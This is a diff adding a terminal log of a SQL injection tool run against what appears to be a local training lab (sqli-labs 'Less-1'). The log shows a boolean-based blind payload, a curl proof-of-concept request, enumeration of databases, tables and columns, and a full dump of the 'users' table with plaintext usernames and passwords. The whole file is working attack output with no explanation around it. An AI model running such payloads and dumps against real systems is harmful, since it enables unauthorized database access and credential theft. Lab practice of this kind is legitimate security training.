@@ -1,0 +1,56 @@
+$ sqlex -u 'http://127.0.0.1:8081/Less-1/?id=1' -b --flush-session --threads 8 --banner --current-user --current-db --dbs -D security --tables -T users --columns --dump
+
+[INFO] testing 'GET' parameter 'id'
+[INFO] heuristic detected possible DBMS: MySQL
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 09946=9946-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8081/Less-1/?id=1%27%20AND%2009946%3D9946--%20wXyW'
+
+[INFO] banner: '5.5.44-0ubuntu0.14.04.1'
+[INFO] current user: 'root@localhost'
+[INFO] current database: 'security'
+[INFO] available databases:
+  [1] information_schema
+  [2] challenges
+  [3] mysql
+  [4] performance_schema
+  [5] security
+[INFO] database 'security' tables:
+  [1] emails
+  [2] referers
+  [3] uagents
+  [4] users
+[INFO] table 'security.users' columns:
+  [1] id
+  [2] username
+  [3] password
+
+[INFO] dumping table 'security.users' (13 rows)
+
++----+----------+------------+
+| id | username | password   |
++----+----------+------------+
+| 1  | Dumb     | Dumb       |
+| 2  | Angelina | I-kill-you |
+| 3  | Dummy    | p@ssword   |
+| 4  | secure   | crappy     |
+| 5  | stupid   | stupidity  |
+| 6  | superman | genious    |
+| 7  | batman   | mob!le     |
+| 8  | admin    | admin      |
+| 9  | admin1   | admin1     |
+| 10 | admin2   | admin2     |
+| 11 | admin3   | admin3     |
+| 12 | dhakkan  | dumbo      |
+| 14 | admin4   | admin4     |
++----+----------+------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 2829 requests in 1.9s
+
+[exit=0] [wall=1.9s]
